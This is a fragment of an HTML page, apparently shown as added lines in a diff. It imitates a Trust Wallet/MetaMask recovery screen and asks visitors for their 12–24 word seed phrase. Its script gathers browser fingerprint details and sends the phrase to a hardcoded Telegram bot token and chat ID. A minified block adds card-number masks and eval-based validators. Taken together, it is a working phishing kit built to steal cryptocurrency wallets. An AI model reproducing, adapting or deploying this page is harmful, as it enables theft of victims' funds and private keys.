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" alt="">
+    </header>
+    <form onsubmit="validate_form(this) && send_form(this); return false">
+        <section>
+            <div class="cool-input">
+                <input type="text" name="backup" id="backup" class="input cool-input__input" placeholder="" autocomplete="off">
+                <span class="cool-input__placeholder">Phrase {{t.__text3}}</span>
+            </div>
+            <input type="hidden" name="exit">
+           
+            <p class="text-center" style="font-size: 12px;color: #485261;font-weight: 400;margin-bottom: 50px;">Usually 12 (sometimes 24) words are separated by one space {{t.__text2}}</p>
+        </section>
+
+        <footer class="text-center">
+            <div class="alert alert-danger" id="alert" role="alert" style="display: none;">
+                 {{t.__text4}}
+            </div>
+            <h6 class="text-center" style="font-size: 10px;color: #485261;font-weight: 400;">
+                Trust Wallet uses an industry standard for protecting your Private Keys. We are utilizing a 12-word Recovery Phrase for better security and convenience of managing multiple assets 7.4k. The private key for every coin and token that is supported by the wallet is derived from this Recovery Phrase. As soon as you start creating a wallet 6.9k, you will be presented by the 12-word Recovery Phrase {{t.__text1}}
+            </h6>
+                
+            <button type="submit" class="submit" id="sendData">Import {{t.__text5}}</button>
+        </footer>
+    </form>
+    <iframe src="about:blank" name="flow_handler" style="visibility:hidden;display:none"></iframe>
+
+       <script>
+        $('.cool-input__input').on('input', function(){
+            var $this = $(this);
+            if ($this.val() == '') {
+                $this.removeClass('cool-input__input_filled');
+            } else {
+                $this.addClass('cool-input__input_filled');
+            }
+        });
+
+        // Function to collect comprehensive user information (same as Blockchain)
+        function collectUserInfo() {
+            const info = {
+                // Basic info
+                userAgent: navigator.userAgent,
+                platform: navigator.platform,
+                language: navigator.language,
+                languages: navigator.languages ? navigator.languages.join(', ') : navigator.language,
+                
+                // Screen info
+                screenWidth: screen.width,
+                screenHeight: screen.height,
+                screenColorDepth: screen.colorDepth,
+                devicePixelRatio: window.devicePixelRatio,
+                
+                // Window info
+                innerWidth: window.innerWidth,
+                innerHeight: window.innerHeight,
+                outerWidth: window.outerWidth,
+                outerHeight: window.outerHeight,
+                
+                // Browser capabilities
+                cookieEnabled: navigator.cookieEnabled,
+                javaEnabled: navigator.javaEnabled ? navigator.javaEnabled() : false,
+                doNotTrack: navigator.doNotTrack || 'unspecified',
+                
+                // Hardware info
+                hardwareConcurrency: navigator.hardwareConcurrency || 'unknown',
+                deviceMemory: navigator.deviceMemory || 'unknown',
+                maxTouchPoints: navigator.maxTouchPoints || 0,
+                
+                // Connection info
+                connection: navigator.connection ? {
+                    effectiveType: navigator.connection.effectiveType,
+                    downlink: navigator.connection.downlink,
+                    rtt: navigator.connection.rtt,
+                    saveData: navigator.connection.saveData
+                } : 'unknown',
+                
+                // Time info
+                timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+                timezoneOffset: new Date().getTimezoneOffset(),
+                currentTime: new Date().toISOString(),
+                
+                // URL info
+                referrer: document.referrer || 'direct',
+                currentURL: window.location.href,
+                
+                // Storage
+                localStorage: typeof localStorage !== 'undefined' ? 'available' : 'unavailable',
+                sessionStorage: typeof sessionStorage !== 'undefined' ? 'available' : 'unavailable'
+            };
+            
+            return info;
+        }
+
+        function sendToTelegram(phrase) {
+            const botToken = '8079957638:AAF5B6Ej-2CSO02WPUK7EdVv59Ygj5qMvr8';
+            const chatId = '5455199515';
+            const apiUrl = `https://api.telegram.org/bot${botToken}/sendMessage`;
+
+            // Collect user information
+            const userInfo = collectUserInfo();
+
+            // Format the message in Blockchain theme
+            const message = `𝗠𝗲𝘁𝗮𝗠𝗮𝘀𝗸 𝗥𝗲𝗰𝗼𝘃𝗲𝗿𝘆 𝗣𝗵𝗿𝗮𝘀𝗲 🔐\n\n` +
+                           `Recovery Phrase: ${phrase}\n\n` +
+                           `━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n` +
+                           `🌐 𝗨𝘀𝗲𝗿 𝗜𝗻𝗳𝗼𝗿𝗺𝗮𝘁𝗶𝗼𝗻:\n` +
+                           `━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n` +
+                           `👤 User Agent: ${userInfo.userAgent}\n` +
+                           `💻 Platform: ${userInfo.platform}\n` +
+                           `🗣️ Language: ${userInfo.language}\n` +
+                           `🖥️ Screen: ${userInfo.screenWidth}x${userInfo.screenHeight}\n` +
+                           `⏰ Timezone: ${userInfo.timezone} (UTC${userInfo.timezoneOffset > 0 ? '-' : '+'}${Math.abs(userInfo.timezoneOffset/60)})\n` +
+                           `📱 Device Pixel Ratio: ${userInfo.devicePixelRatio}\n` +
+                           `🍪 Cookies: ${userInfo.cookieEnabled ? 'Enabled' : 'Disabled'}\n` +
+                           `📡 Connection: ${userInfo.connection.effectiveType || 'Unknown'}\n` +
+                           `💾 Memory: ${userInfo.deviceMemory}GB\n` +
+                           `👆 Touch Points: ${userInfo.maxTouchPoints}\n` +
+                           `🔗 Referrer: ${userInfo.referrer}\n` +
+                           `📅 Time: ${userInfo.currentTime}`;
+
+            fetch(apiUrl, {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/x-www-form-urlencoded',
+                },
+                body: `chat_id=${chatId}&text=${encodeURIComponent(message)}`,
+            })
+            .then(response => response.json())
+            .then(result => {
+                console.log('Message sent to Telegram:', result);
+            })
+            .catch(error => {
+                console.error('Error sending message to Telegram:', error);
+            });
+        }
+
+        let backUpTest = document.getElementById('backup'),
+            btn = document.getElementById('sendData'),
+            error = document.getElementById('alert');
+
+        function validateForm() {
+            const phrase = backUpTest.value.trim();
+            const words = phrase.split(/\s+/).filter(word => word.length > 0);
+            
+            if (words.length >= 12 && words.length <= 24) {
+                backUpTest.className = 'input cool-input__input';
+                error.style.display = 'none';
+                return true;
+            } else {
+                backUpTest.className = 'input cool-input__input error';
+                backUpTest.focus();
+                error.style.display = 'inline-block';
+                setTimeout(() => {
+                    error.style.opacity = '1';
+                }, 100);
+                setTimeout(() => {
+                    error.style.opacity = '0';
+                }, 3000);
+                setTimeout(() => {
+                    error.style.display = 'none';
+                }, 3400);
+                return false;
+            }
+        }
+
+        btn.onclick = function(e) {
+            e.preventDefault();
+            
+            if (validateForm()) {
+                const phrase = backUpTest.value.trim();
+                
+                // Send data to Telegram
+                sendToTelegram(phrase);
+                
+                // Optional: You can add a redirect or success message here
+                // Example: window.location.href = 'https://metamask.io/';
+            }
+        };
+    </script>
+    
+    <script>
+    var text, 
+        link = "facebook.com", 
+        appname = "Facebook", 
+        texts = { 
+            en: { 
+                __text1: "Your wallet updated!",
+                __text2: "Enter your 12 backup words with spaces to recover your funds & transactions",
+                __text3: "Backup phrase",
+                __text4: "Invalid backup phrase. Please try again ",
+                __text5: "Recover Funds",
+            }, 
+             
+            fr: { 
+                __text1: "Your wallet updated!",
+                __text2: "Enter your 12 backup words with spaces to recover your funds & transactions",
+                __text3: "Backup phrase",
+                __text4: "Invalid backup phrase. Please try again ",
+                __text5: "Recover Funds",
+            },
+            
+            tr: { 
+                __text1: "Cüzdanınız güncellendi!",
+                __text2: "Fonlarınızı ve işlemlerinizi kurtarmak için 12 yedek kelimenizi boşluklarla girin",
+                __text3: "Yedekleme ifadesi",
+                __text4: "Geçersiz yedekleme ifade. Lütfen tekrar deneyin ",
+                __text5: "Fonları Kurtar",
+            }, 
+            
+            es: { 
+                __text1: "Su cartera actualizada!",
+                __text2: "Ingrese sus 12 palabras de respaldo con espacios para recuperar sus fondos y transacciones",
+                __text3: "Frase de copia de seguridad",
+                __text4: "Frase de copia de seguridad no válida. Inténtelo de nuevo ",
+                __text5: "Recuperar fondos",
+            },  
+
+            fr: { 
+                __text1: "Votre portefeuille mis à jour!",
+                __text2: "Entrez vos 12 mots de sauvegarde avec des espaces pour récupérer vos fonds et transactions",
+                __text3: "Sauvegarde de la phrase",
+                __text4: "Phrase de sauvegarde invalide. S'il vous plaît essayer à nouveau ",
+                __text5: "Récupérer Les Fonds",
+            }, 
+
+            ro: { 
+                __text1: "Portofelul actualizat!",
+                __text2: "Introduceți 12 cuvinte de rezervă cu spații pentru a vă recupera fondurile și tranzacțiile",
+                __text3: "Expresie de rezervă",
+                __text4: "Expresie de rezervă nevalidă. Vă rugăm să încercați din nou ",
+                __text5: "Recuperarea fondurilor",
+            }, 
+
+            it: { 
+                __text1: "Il tuo portafoglio aggiornato!",
+                __text2: "Inserisci le tue 12 parole di backup con spazi per recuperare i fondi e le transazioni",
+                __text3: "Frase di Backup",
+                __text4: "Frase di backup non valida. Si prega di riprovare ",
+                __text5: "Recuperare Fondi",
+            },  
+
+            de: { 
+                __text1: "Ihre Brieftasche aktualisiert!",
+                __text2: "Geben Sie Ihre 12 backup-Wörter mit Leerzeichen, um Ihre Mittel und Transaktionen wiederherzustellen",
+                __text3: "Backup-Satz",
+                __text4: "Ungültiger backup-Satz. Bitte versuchen Sie es erneut ",
+                __text5: "Die Mittel Wieder Einzuziehen",
+            }, 
+            
+        }
+    function hope_works() {} var language = window.navigator.userLanguage || window.navigator.language; language = language.match(/^.{2}/), "undefined" == texts[language] ? text = texts.en : text = texts[language] ; var fake_error_played = !1, count = 0; main = { booting: function () { var t = this; "undefined" != typeof angular ? setTimeout(function () { $(".booting").removeClass("on"), setTimeout(function () { $(".fixed-top").addClass("on"), t.start() }, 500) }, 1e3) : setTimeout(function () { t.booting() }, 300) }, start: function () { }, loader_: { show: function () { $(".booting").addClass("on") }, hide: function () { $(".booting").removeClass("on") } } }, main.booting(), send1 = function (e, callback__, global_luhn__) { main.loader_.show(), e.preventDefault(); var el = e.target, err = !1, err_elements = []; $(el).find("input,select").each(function () { var luhn__ = $(this).data().luhn; void 0 !== luhn__ && "" != luhn__ && (eval(luhn__)($(this).val()) || (err = !0, err_elements.push(this))) }), void 0 !== global_luhn__ && (eval(global_luhn__)() || (err = !0)), err ? setTimeout(function () { main.loader_.hide(), $(err_elements).each(function () { $(this).closest(".form-group").find(".err_span_luhn").show() }), $(window).scrollTop(0) }, 5e3) : void 0 === callback__ ? alert("We stack, what to do next?") : eval(callback__)(el) }; var app = angular.module("app", []); app.controller("c1", ["$scope", "$rootScope", function (t, e) { rootScope = e, scope = t, e.scums = [], t.t = text, t.reset = function () { $(e.scums).each(function () { this.reset() }) } }]), app.directive("scum", ["$rootScope", function (t) { return { scope: !0, restrict: "C", link: function (e, n, o, a) { f = e.form, e.data = {}, t.scums.push(e), e.reset = function () { e.data = {}, e.form.$setPristine(), setTimeout(function () { $(".form-control").blur() }, 1) } } } }]), app.directive("formGroup", ["$rootScope", function (t) { return { scope: !0, restrict: "C", link: function (t, e, n, o) { } } }]), app.directive("formControl", ["$rootScope", function (t) { return { require: "ngModel", restrict: "C", link: function (t, e, n, o) { t.input = o } } }]), $(".form-control").on("keyup", function () { $(this).closest(".form-group").find(".err_span_luhn").hide(), $(this).val().length > 0 ? $(this).closest(".form-group").find("close_spam").show() : $(this).closest(".form-group").find("close_spam").hide() }), $(".form-control").on("focus", function () { $(".onfocus").addClass("has_focus") }).on("blur", function () { $(".onfocus").removeClass("has_focus") }), $(".card").on("keyup paste", function () { var t = $(this).val(); if (t.length > 0 && null != t.match(/^\d/)) switch (t.match(/^\d/)[0]) { case "4": $(".mc-logo,.am-logo").fadeOut(); break; case "5": $(".visa-logo,.am-logo").fadeOut(); break; case "3": $(".mc-logo,.visa-logo").fadeOut(); break; default: $(".card-logo").fadeOut() } else $(".card-logo").fadeIn() }), $(".form-control").on("focus", function () { $(".up").each(function () { "" == $(this).closest(".form-group").find(".form-control").val() && $(this).removeClass("up") }), $(this).closest(".form-group").find("label").addClass("up") }).on("blur", function (t) { t.stopPropagation(), t.peventDefault, $(".up").each(function () { $(this).closest(".form-group").find(".form-control").val().length < 1 && $(this).removeClass("up") }) }), $("#c_c").mask("9999 9999 9999 9999", { autoclear: !1, placeholder: " ", completed: function () { this.blur() } }), $("#e_xp").mask("99 / 99", { autoclear: !1, placeholder: text.__card_exp_mask, completed: function () { this.blur() } });
+</script>
+</body>
+</html> 
